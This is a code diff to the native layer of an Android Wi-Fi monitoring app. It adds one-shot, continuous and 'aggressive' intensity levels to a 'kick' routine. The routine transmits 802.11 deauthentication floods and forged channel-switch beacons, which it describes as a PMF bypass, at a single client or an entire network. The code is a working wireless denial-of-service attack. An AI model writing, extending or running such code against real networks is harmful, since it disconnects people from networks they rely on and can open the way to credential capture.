@@ -772,10 +772,16 @@ bool kickSend(const uint8_t *body, size_t n, const std::vector<uint8_t> &rt) {
     return g_radio->send_packet(pkt.data(), pkt.size());
 }
 
-// The continuous kick's send loop (see the globals above): every 250 ms a
-// deauth burst (4 frames, reason 7, the one-shot kick's builder) and/or a
-// 5-beacon CSA train with switch count 5→1, until kickStop()/a restart or
-// the capture ends. Each tick takes g_kick_mu ALONE and re-checks
+// The continuous kick's send loop (see the globals above): every tick a
+// deauth burst (reason 7, the one-shot kick's builder) and/or a CSA
+// beacon train with a descending switch count, until kickStop()/a restart
+// or the capture ends. Intensity (user, 2026-12-23) is pacing only:
+// 0 = one-shot — ONE tick of the v177 register (16 deauths, a 5-beacon
+// train) and the loop stops itself (hold released, counter left for the
+// service's delayed kickStop to read and log reason=oneshot); 1 =
+// continuous — 250 ms / 4 deauths / 5-beacon train (v178's behavior);
+// 2 = aggressive — both dimensions doubled (100 ms / 8 / 10-beacon train).
+// Each tick takes g_kick_mu ALONE and re-checks
 // TX-armed under it, so a tick that starts after the radio died sends
 // nothing; the mutex is not held across ticks, so teardown never waits a
 // whole kick. When the loop holds a channel, a tick sends only once the hop
@@ -783,9 +789,13 @@ bool kickSend(const uint8_t *body, size_t n, const std::vector<uint8_t> &rt) {
 // frames on the previous hop channel. Unheld (unknown AP channel, deauth
 // only) it hops along: the sustained version of the one-shot kick.
 void kickLoop(const uint8_t *ap, const uint8_t *client, int mode, int annCh, int newCh,
-              const std::string &ssid) {
+              const std::string &ssid, int intensity) {
     const bool wantDeauth = mode != 1;  // 0 = deauth, 2 = both
     const bool wantCsa = mode != 0;      // 1 = CSA, 2 = both
+    const bool oneShot = intensity == 0;
+    const int tickMs = intensity == 2 ? 100 : 250;
+    const int deauths = oneShot ? 16 : intensity == 2 ? 8 : 4;
+    const int train = intensity == 2 ? 10 : 5;
     while (g_kick_active.load() && !g_stop.load() && g_running.load()) {
         int sent = 0;
         // Any exception acts like a send failure: break, don't let it escape
@@ -799,7 +809,7 @@ void kickLoop(const uint8_t *ap, const uint8_t *client, int mode, int annCh, int
                     if (hold == 0 || cur == hold) {
                         const std::vector<uint8_t> &rt = (cur >= 1 && cur <= 14) ? g_rt_24 : g_rt_5;
                         if (wantDeauth) {
-                            for (int i = 0; i < 4; i++) {
+                            for (int i = 0; i < deauths; i++) {
                                 std::vector<uint8_t> f =
                                     devourer::sta::mgmt_hdr(devourer::sta::kFcDeauth, client, ap, ap);
                                 devourer::sta::put_le16(f, 7);
@@ -811,7 +821,7 @@ void kickLoop(const uint8_t *ap, const uint8_t *client, int mode, int annCh, int
                         if (wantCsa) {
                             // AngryOxide PMF bypass: beacons are broadcast and
                             // carry no MME, so clients cannot filter them.
-                            for (int count = 5; count >= 1; count--) {
+                            for (int count = train; count >= 1; count--) {
                                 std::vector<uint8_t> f =
                                     whyfi::buildCsaBeacon(ap, ssid, annCh, newCh, count);
                                 if (f.empty()) break;  // SSID refused — the train is aborted
@@ -831,7 +841,16 @@ void kickLoop(const uint8_t *ap, const uint8_t *client, int mode, int annCh, int
             trace("kick: tick threw, stopping the loop");
             break;
         }
-        std::this_thread::sleep_for(std::chrono::milliseconds(250));
+        if (oneShot) {
+            // The one-shot kick is its own stop: the hold releases for the
+            // hop loop, the counter stays (kickStop's exchange is the only
+            // zeroing) so the service's delayed bookkeeping reads the true
+            // total and logs kick_stop reason=oneshot.
+            g_kick_active = false;
+            g_kick_channel = 0;
+            break;
+        }
+        std::this_thread::sleep_for(std::chrono::milliseconds(tickMs));
     }
 }
 
@@ -1258,7 +1277,10 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kick(JNIEnv *env, jobject, jstring ap
 // "from" apMac to clientMac (empty = the whole BSS), until kickStop(), a
 // new kickStart, or the capture ends. mode is MonitorKickMode.native
 // (0 deauth, 1 CSA, 2 both; anything else falls back to deauth, the same
-// stale-pairing guard as the Kotlin side's fromNative). Returns the channel
+// stale-pairing guard as the Kotlin side's fromNative); intensity is
+// MonitorKickIntensity.native (0 one-shot, 1 continuous, 2 aggressive;
+// anything else falls back to continuous, the Kotlin side's fromNative).
+// Returns the channel
 // the hop loop holds for the kick (the AP's announced channel, ≥ 1), 0
 // when it runs unheld (unknown or not holdable channel, deauth only), or
 // negative on refusal: -1 no capture / TX never armed / a bad MAC, -2 CSA
@@ -1266,7 +1288,7 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kick(JNIEnv *env, jobject, jstring ap
 // 802.11 limit.
 extern "C" JNIEXPORT jint JNICALL
 Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStart(JNIEnv *env, jobject, jstring apStr, jstring clientStr,
-                                                     jint mode) {
+                                                     jint mode, jint intensity) {
     const std::string apS = jstr(env, apStr), clS = jstr(env, clientStr);
     if (!g_running.load() || !g_tx_armed.load()) return -1;
     uint8_t ap[6], client[6];
@@ -1281,6 +1303,7 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStart(JNIEnv *env, jobject, jstri
     else
         for (int i = 0; i < 6; i++) client[i] = 0xff;  // whole BSS
     if (mode != 0 && mode != 1 && mode != 2) mode = 0;
+    if (intensity != 0 && intensity != 1 && intensity != 2) intensity = 1;
     // The AP's facts for the hold and the beacon body — copied out under the
     // map's lock; never read under g_sets_mu while sending.
     int annCh = 0, newCh = 0;
@@ -1325,11 +1348,12 @@ Java_com_whyfi_app_usbmon_UsbMonitorNative_kickStart(JNIEnv *env, jobject, jstri
         g_kick_active = true;
         // The lambda copies the MAC arrays (a std::thread ctor would decay
         // them to pointers into this frame).
-        g_kick_thread = std::thread([ap, client, mode, annCh, newCh, ssid] {
-            kickLoop(ap, client, mode, annCh, newCh, ssid);
+        g_kick_thread = std::thread([ap, client, mode, annCh, newCh, ssid, intensity] {
+            kickLoop(ap, client, mode, annCh, newCh, ssid, intensity);
         });
     }
-    trace("kick: continuous " + std::string(mode == 1 ? "CSA" : mode == 2 ? "both" : "deauth") +
+    trace("kick: " + std::string(intensity == 0 ? "one-shot" : intensity == 2 ? "aggressive" : "continuous") +
+          " " + std::string(mode == 1 ? "CSA" : mode == 2 ? "both" : "deauth") +
           " from " + apS + " to " + (clS.empty() ? "the whole BSS" : clS) +
           (hold > 0 ? " on channel " + std::to_string(hold)
                     : annCh != 0 ? " (channel " + std::to_string(annCh) + " not holdable, hopping)"
